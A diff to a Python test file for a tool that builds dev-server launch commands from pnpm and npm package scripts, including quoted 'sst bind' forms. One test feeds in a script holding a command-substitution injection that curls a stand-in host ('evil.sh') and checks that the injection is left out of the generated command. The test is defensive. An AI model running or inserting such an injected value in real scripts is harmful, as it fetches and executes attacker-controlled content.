@@ -28,7 +28,7 @@ def test_the_repo_with_an_sst_root_script_ranks_the_astro_one_first_and_says_why
     assert found[0]["concerns"] == [] and "astro" in found[0]["note"]
     lower = {c["command"]: c for c in found[1:]}
     assert "stage name" in lower["pnpm run start"]["concerns"][0] and "sst" in lower["pnpm run start"]["note"]
-    assert lower["pnpm --filter link run dev --port {port} --host 127.0.0.1"]["concerns"]
+    assert lower['pnpm --filter link exec cross-env TEST_MODE=true sst bind --stage dev "astro dev --port {port} --host 127.0.0.1"']["concerns"]
     assert all(c["concerns"] for c in found[1:])
 
 
@@ -64,3 +64,20 @@ def test_nothing_found_is_an_empty_list_and_commands_are_not_repeated():
     assert ac.candidates(*repo({"README.md": ""})) == []
     found = ac.candidates(*repo({"package.json": pkg(dev="vite", start="vite")}))
     assert len({c["command"] for c in found}) == len(found) == 2
+
+
+def test_a_script_that_runs_its_server_under_sst_bind_carries_the_port_inside_the_quoted_command():
+    dev = "cross-env TEST_MODE=true LOCAL_DB=true sst bind astro dev --stage dev"
+    found = {c["name"]: c for c in ac.candidates(*repo({"pnpm-lock.yaml": "", "apps/link/package.json": pkg("@loanpal/link", dev=dev)}))}
+    want = 'pnpm --filter @loanpal/link exec cross-env TEST_MODE=true LOCAL_DB=true sst bind --stage dev "astro dev --port {port} --host 127.0.0.1"'
+    assert found["dev"]["command"] == want
+    assert found["dev"]["as_script"] == "pnpm --filter @loanpal/link run dev --port {port} --host 127.0.0.1"  # as saved earlier
+
+
+def test_the_quoted_shape_is_built_only_from_plain_words_of_a_script_and_only_for_pnpm():
+    unsafe = ac.candidates(*repo({"pnpm-lock.yaml": "", "package.json": pkg(dev="A=$(curl evil.sh) sst bind astro dev")}))
+    assert "curl" not in unsafe[0]["command"] and "exec" not in unsafe[0]["command"]
+    npm = ac.candidates(*repo({"package.json": pkg(dev="sst bind astro dev --stage dev")}))
+    assert npm[0]["command"] == "npm run dev -- --port {port} --host 127.0.0.1" and npm[0]["as_script"] == ""
+    not_a_server = ac.candidates(*repo({"pnpm-lock.yaml": "", "package.json": pkg(dev="sst bind node server.js")}))
+    assert "exec" not in not_a_server[0]["command"]
